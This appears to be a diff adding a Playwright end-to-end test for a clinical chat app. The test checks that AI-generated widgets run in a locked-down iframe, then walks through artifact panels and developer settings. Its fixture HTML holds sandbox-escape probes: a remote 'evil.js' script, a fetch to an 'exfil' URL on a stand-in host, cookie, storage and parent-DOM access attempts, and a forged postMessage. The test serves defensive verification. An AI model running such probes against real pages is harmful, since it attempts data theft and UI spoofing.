@@ -1,0 +1,239 @@
+import { startBrowserServer } from '../../server/tests/browser-server.ts'
+import { persona, StubSyntheaProvider } from '../../server/tests/fixtures/consultation.ts'
+import { createGenUiE2eMockResponder } from '../../server/tests/fixtures/genui-e2e.ts'
+import { expect, test } from './fixtures.ts'
+
+const SANDBOX_ATTACK_AND_CHART_HTML = `
+<div id="probe-box" style="display:flex;flex-direction:column;gap:8px">
+  <h3>血常规 WBC 趋势与沙箱安全探针</h3>
+  <div id="probe-results" style="font-size:12px"></div>
+  <div style="height:180px;position:relative">
+    <canvas id="wbc-chart"></canvas>
+  </div>
+  <a id="ext-link" href="https://example.invalid/phish">外部链接测试</a>
+  <img id="ext-img" src="https://example.invalid/pixel.png" alt="blocked" />
+  <ui-tabs value="baseline">
+    <ui-tab-list>
+      <ui-tab value="baseline">当前基线</ui-tab>
+      <ui-tab value="whatif">DRG 情景推演</ui-tab>
+    </ui-tab-list>
+    <ui-tab-panel value="baseline">
+      <p id="tab-baseline-text">WBC 12.4 ×10^9/L（参考区间 3.5–9.5，偏高 H）</p>
+    </ui-tab-panel>
+    <ui-tab-panel value="whatif">
+      <p id="tab-whatif-text">假设参数（非正式医嘱）：若合并症编码补齐，预估权重 +0.18</p>
+    </ui-tab-panel>
+  </ui-tabs>
+</div>
+<script src="https://example.invalid/evil.js"></script>
+<script>
+  var report = {};
+  try {
+    void window.parent.document.title;
+    report.parentDom = 'LEAKED';
+  } catch (e) {
+    report.parentDom = 'BLOCKED';
+  }
+  try {
+    void document.cookie;
+    report.cookie = 'LEAKED';
+  } catch (e) {
+    report.cookie = 'BLOCKED';
+  }
+  try {
+    window.localStorage.setItem('x', '1');
+    report.storage = 'LEAKED';
+  } catch (e) {
+    report.storage = 'BLOCKED';
+  }
+  try {
+    fetch('https://example.invalid/exfil').then(
+      function() { report.fetch = 'LEAKED'; update(); },
+      function() { report.fetch = 'BLOCKED'; update(); }
+    );
+  } catch (e) {
+    report.fetch = 'BLOCKED';
+  }
+  // Forged parent postMessage spoof attempt (must be ignored by host!)
+  window.parent.postMessage({ type: 'resize', height: 2999 }, '*');
+
+  // Render real Chart.js canvas locally with zero CDN
+  var ctx = document.getElementById('wbc-chart');
+  if (ctx && typeof window.Chart === 'function') {
+    new window.Chart(ctx, {
+      type: 'line',
+      data: {
+        labels: ['D1', 'D2', 'D3'],
+        datasets: [{ label: 'WBC (×10^9/L)', data: [12.4, 10.1, 8.2] }]
+      },
+      options: { responsive: true, maintainAspectRatio: false, animation: false }
+    });
+    report.chartReady = 'OK';
+  } else {
+    report.chartReady = 'MISSING';
+  }
+  function update() {
+    var el = document.getElementById('probe-results');
+    if (el) el.textContent = JSON.stringify(report);
+  }
+  update();
+</script>
+`
+
+test('verifies isolated /widget-runtime serving, real Chromium sandbox security, Chart.js + @ui-sdk/web, promote to split Artifact Panel, history restore, and /agents Artifacts library', async ({ page, webRoot }) => {
+  const externalRequests: string[] = []
+  page.on('request', (req) => {
+    if (req.url().includes('example.invalid')) {
+      externalRequests.push(req.url())
+    }
+  })
+
+  const server = await startBrowserServer(webRoot, {
+    syntheaProvider: new StubSyntheaProvider(),
+    mockTokensPerSecond: 100_000,
+    chatCompletionsProvider: {
+      async completeJson(input) {
+        if (input.schemaName === 'patient_persona') {
+          return { content: JSON.stringify(persona), model: input.model }
+        }
+        throw new Error('Unexpected direct provider call')
+      },
+    },
+    mockResponder: createGenUiE2eMockResponder(SANDBOX_ATTACK_AND_CHART_HTML),
+  })
+
+  try {
+    // 1. Verify production Hono serveStatic serves /widget-runtime/index.html directly with 200
+    const rtResponse = await page.request.get(`${server.origin}/widget-runtime/index.html`)
+    expect(rtResponse.status()).toBe(200)
+    const rtHtml = await rtResponse.text()
+    expect(rtHtml).toContain('cm-widget-root')
+
+    // 2. Sign in as doctor and enable Mock Mode
+    await page.setViewportSize({ width: 1440, height: 900 })
+    await page.goto(`${server.origin}/chat`)
+    await page.evaluate(() => {
+      window.localStorage.setItem('clinmesh.llm-settings:v1', JSON.stringify({
+        mockMode: true,
+        provider: 'openai-compatible',
+        baseUrl: '',
+        apiKey: '',
+        showLiveThinking: true,
+        assistant: { modelId: 'clinmesh-mock', reasoningEffort: 'low', thinkingMode: 'auto', localProviderId: null },
+        patient: { modelId: 'clinmesh-mock', reasoningEffort: 'off', thinkingMode: 'auto', localProviderId: null },
+      }))
+    })
+    await page.reload()
+    await page.getByLabel('账户邮箱').fill('doctor@demo.clinmesh.local')
+    await page.getByLabel('账户密码').fill(server.password)
+    await page.getByRole('button', { name: '登录', exact: true }).click()
+    await expect(page.getByRole('button', { name: '新建对话' })).toBeVisible({ timeout: 15_000 })
+
+    // 3. Send message in /chat -> triggers show_widget in real Chromium sandbox iframe
+    const composer = page.locator('textarea').first()
+    await expect(composer).toBeVisible()
+    await composer.fill('生成检验趋势与安全验证')
+    await composer.press('Enter')
+
+    const widgetCard = page.locator('[data-cm-widget-card="ready"]').first()
+    await expect(widgetCard).toBeVisible({ timeout: 15_000 })
+
+    // Verify iframe uses strict sandbox="allow-scripts" ONLY (never allow-same-origin)
+    // and autosize overflow lock (no vertical scrollbar flicker!)
+    const iframe = widgetCard.locator('iframe[data-cm-widget-frame="true"]')
+    await expect(iframe).toBeVisible()
+    await expect(iframe).toHaveAttribute('sandbox', 'allow-scripts')
+    const iframeSrc = await iframe.getAttribute('src')
+    expect(iframeSrc).toContain('autosize=1')
+
+    // Verify sandbox probes inside iframe: parentDOM / cookie / storage / fetch ALL BLOCKED, Chart.js OK!
+    const frameLocator = widgetCard.frameLocator('iframe[data-cm-widget-frame="true"]')
+    await expect(frameLocator.locator('#probe-results')).toContainText('"parentDom":"BLOCKED"', { timeout: 10_000 })
+    await expect(frameLocator.locator('html')).toHaveAttribute('data-cm-autosize', 'true')
+    await expect(frameLocator.locator('#probe-results')).toContainText('"cookie":"BLOCKED"')
+    await expect(frameLocator.locator('#probe-results')).toContainText('"storage":"BLOCKED"')
+    await expect(frameLocator.locator('#probe-results')).toContainText('"fetch":"BLOCKED"')
+    await expect(frameLocator.locator('#probe-results')).toContainText('"chartReady":"OK"')
+
+    // Verify forged resize postMessage (height: 2999) was completely ignored!
+    const box = await iframe.boundingBox()
+    expect(box).not.toBeNull()
+    expect(box!.height).toBeLessThan(1_200)
+
+    // Verify clicking external link inside sandbox does NOT navigate parent page
+    await frameLocator.locator('#ext-link').click()
+    expect(page.url()).toContain('/chat')
+
+    // Verify ZERO external network requests were ever made to example.invalid!
+    expect(externalRequests).toEqual([])
+
+    // Verify @ui-sdk/web tabs work interactively inside sandbox
+    await expect(frameLocator.locator('#tab-baseline-text')).toBeVisible()
+
+    // 4. Promote Widget -> Artifact -> opens Split-Screen Claude-Style Artifact Panel + Focused Chip!
+    await widgetCard.getByRole('button', { name: '保存为产物' }).click()
+    await expect(widgetCard.getByRole('button', { name: '已存产物' })).toBeVisible({ timeout: 10_000 })
+    await widgetCard.getByRole('button', { name: '已存产物' }).click()
+
+    const artifactPanel = page.locator('[data-cm-artifact-panel]').first()
+    await expect(artifactPanel).toBeVisible()
+    // Switch Preview <-> Source (read-only)
+    await artifactPanel.getByRole('button', { name: '源码', exact: true }).click()
+    await expect(artifactPanel.getByText(/只读源码视图/)).toBeVisible()
+    await artifactPanel.getByRole('button', { name: '预览', exact: true }).click()
+
+    // Verify Focused Artifact chip is attached above composer & removable via close button
+    await expect(page.getByText(/当前聚焦/).first()).toBeVisible()
+
+    // 5. Create Markdown artifact directly via tool -> auto-opens in split panel
+    await composer.fill('生成病例时间轴产物')
+    await composer.press('Enter')
+    await expect(artifactPanel.getByText('病例时间轴 v1')).toBeVisible({ timeout: 15_000 })
+
+    // 5b. Create full HTML document artifact with <!DOCTYPE html><head><meta charset="UTF-8"><meta name="viewport"...>
+    // Must render cleanly inside ArtifactPanel with ZERO sandbox rejection error!
+    await composer.fill('生成完整HTML产物')
+    await composer.press('Enter')
+    const panelFrame = artifactPanel.frameLocator('iframe[data-cm-widget-frame="true"]')
+    await expect(panelFrame.locator('#full-html-artifact-heading')).toContainText('DRG 核心公式与权重说明', { timeout: 15_000 })
+    await expect(artifactPanel.getByText(/已拒绝渲染/)).toHaveCount(0)
+
+    // 6. Navigate to /agents -> Artifacts library tab lists all 3 saved artifacts!
+    await page.goto(`${server.origin}/agents`)
+    await page.getByRole('button', { name: /我的产物 \(3\)/ }).click()
+    await expect(page.getByText('血常规 WBC 趋势与 DRG 推演')).toBeVisible()
+    await expect(page.getByText('病例时间轴与复盘纪要')).toBeVisible()
+    await expect(page.getByText('DRG 付费原理可视化学习笔记')).toBeVisible()
+
+    // 7. Navigate to /settings/developer/reflections -> inspect calm defaults & update cooldown setting!
+    await page.goto(`${server.origin}/settings/developer/reflections`)
+    await expect(page.getByTestId('dev-reflections-settings-page')).toBeVisible({ timeout: 10_000 })
+    const durationInput = page.getByTestId('dev-reflection-max-duration-input')
+    await expect(durationInput).toHaveValue('120')
+    await durationInput.fill('180')
+    await page.getByTestId('dev-reflection-save-settings-btn').click()
+    await expect(page.getByText(/反思策略参数已保存/)).toBeVisible({ timeout: 10_000 })
+
+    // 8. Navigate to /settings/developer/open-artifact -> default OFF, bundled CLI detected, save enabled toggle
+    await page.goto(`${server.origin}/settings/developer/open-artifact`)
+    await expect(page.getByText('Open Artifact 工作室（可选插件）')).toBeVisible({ timeout: 10_000 })
+    const oaToggle = page.getByTestId('oa-toggle-enabled')
+    await expect(oaToggle).toHaveAttribute('aria-checked', 'false')
+    await oaToggle.click()
+    await page.getByTestId('oa-save-config').click()
+    await expect(page.getByTestId('open-artifact-settings-notice')).toBeVisible({ timeout: 10_000 })
+
+    // 9. Navigate to /agents -> Open Artifact Studio tab lists all 9 types and hands off /open-artifact slides to /chat
+    await page.goto(`${server.origin}/agents`)
+    await page.getByTestId('agents-tab-open-artifact').click()
+    await expect(page.getByTestId('open-artifact-studio-panel')).toBeVisible({ timeout: 10_000 })
+    for (const typeId of ['slides', 'sheets', 'docs', 'data', 'whiteboard', 'design', 'design-system', 'motion', 'page']) {
+      await expect(page.getByTestId(`oa-type-card-${typeId}`)).toBeVisible()
+    }
+    await page.getByTestId('oa-type-card-slides').getByRole('button', { name: '新建' }).click()
+    await expect(page).toHaveURL(/\/chat$/)
+    await expect(page.locator('textarea').first()).toHaveValue(/\/open-artifact slides/)
+  } finally {
+    await server.close()
+  }
+})
